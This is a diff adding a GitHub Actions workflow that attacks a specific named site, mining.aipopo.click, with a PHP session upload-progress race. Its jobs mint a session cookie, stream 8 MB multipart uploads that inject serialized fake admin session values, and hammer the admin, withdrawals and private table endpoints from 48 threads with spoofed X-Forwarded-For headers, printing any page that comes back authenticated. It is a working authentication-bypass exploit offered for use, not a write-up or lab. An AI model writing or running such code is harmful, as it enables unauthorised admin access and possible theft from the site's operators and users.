@@ -1,0 +1,82 @@
+name: miningrace2
+on: workflow_dispatch
+jobs:
+  prep:
+    runs-on: ubuntu-latest
+    outputs:
+      cookies: ${{ steps.c.outputs.cookies }}
+    steps:
+      - id: c
+        name: mint a real shared PHP session
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings(); s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0'}); s.verify=False
+          r=s.get('https://mining.aipopo.click/admin/login.php',timeout=15)
+          print('PREP',r.status_code,s.cookies.get_dict(),r.raw.headers.getlist('Set-Cookie'),flush=True)
+          print('PREP_RAW_COOKIES',r.headers.get('set-cookie'),flush=True)
+          ck='; '.join(f'{k}={v}' for k,v in s.cookies.get_dict().items())
+          print('COOKIE_HEADER='+ck)
+          open('/tmp/ck.txt','w').write(ck)
+          PY
+          echo "cookies=$(cat /tmp/ck.txt)" >> "$GITHUB_OUTPUT"
+  uploader:
+    needs: prep
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    steps:
+      - name: stream multipart uploads with forged admin session keys
+        env:
+          COOKIES: ${{ needs.prep.outputs.cookies }}
+        run: |
+          python3 - <<'PY'
+          import os,socket,ssl,time,uuid
+          ck=os.environ['COOKIES']; print('UPLOAD_COOKIES',ck,flush=True)
+          val='x|s:4:"temp";admin_logged_in|b:1;is_admin|b:1;authenticated|b:1;logged_in|b:1;logged|b:1;login|b:1;admin|b:1;uid|i:1;user_id|i:1;userid|i:1;admin_id|i:1;role|s:5:"admin";authorty|s:9:"godfather";authority|s:5:"admin";usrname|s:5:"admin";username|s:5:"admin";admin_username|s:5:"admin";admin_user|s:5:"admin";user|s:5:"admin";x'
+          ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+          time.sleep(18)
+          for rnd in range(24):
+            boundary='----race'+uuid.uuid4().hex
+            pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
+                 f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="big.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
+            tail=f'\r\n--{boundary}--\r\n'.encode(); total=8*1024*1024; file_len=total-len(pre)-len(tail)
+            headers=(f'POST /admin/login.php HTTP/1.1\r\nHost: mining.aipopo.click\r\nUser-Agent: Mozilla/5.0\r\nCookie: {ck}\r\nContent-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+            try:
+              s=ctx.wrap_socket(socket.create_connection(('mining.aipopo.click',443),timeout=20),server_hostname='mining.aipopo.click'); s.sendall(headers+pre)
+              chunk=b'R'*262144; sent=0
+              while sent<file_len:
+                n=min(len(chunk),file_len-sent); s.sendall(chunk[:n]); sent+=n
+              s.sendall(tail); data=s.recv(1024); print('ROUND',rnd,repr(data[:220]),flush=True)
+            except Exception as e: print('ROUNDERR',rnd,repr(e),flush=True)
+            try: s.close()
+            except: pass
+          PY
+  poller:
+    needs: prep
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    steps:
+      - name: hammer mining admin while forged session upload is active
+        env:
+          COOKIES: ${{ needs.prep.outputs.cookies }}
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time,concurrent.futures,threading,os
+          urllib3.disable_warnings(); ck=os.environ['COOKIES']; A='https://mining.aipopo.click'; W='https://wss.aipopo.click'
+          print('POLL_COOKIES',ck,flush=True); start=time.time(); stop=time.time()+180; found=threading.Event(); count={}
+          urls=[(A+'/admin/users.php','admin'),(A+'/admin/','adminroot'),(A+'/admin/withdrawals.php','withdraw'),(W+'/private/check_table.php','table')]
+          def worker(idx):
+            i=0
+            while time.time()<stop and not found.is_set():
+              i+=1; name,url=urls[(idx+i)%len(urls)][1],urls[(idx+i)%len(urls)][0]
+              try:
+                r=requests.get(url,headers={'User-Agent':'Mozilla/5.0','Cookie':ck,'X-Forwarded-For':f'198.51.{idx}.{i%250+1}'},timeout=4,verify=False,allow_redirects=False)
+                ok=(name=='table' and 'Users表结构' in r.text) or (name in ('admin','adminroot','withdraw') and r.status_code==200 and '管理后台 - 登录' not in r.text and r.headers.get('location') is None)
+                count[name]=count.get(name,0)+1
+                if ok:
+                  print('FOUND',name,idx,r.status_code,len(r.content),r.headers.get('location'),repr(r.text[:5000]),flush=True); found.set(); return
+              except Exception: pass
+          print('POLL_START',flush=True)
+          with concurrent.futures.ThreadPoolExecutor(max_workers=48) as ex: list(ex.map(worker,range(48)))
+          print('POLL_DONE',time.time()-start,count,'found',found.is_set(),flush=True)
+          PY
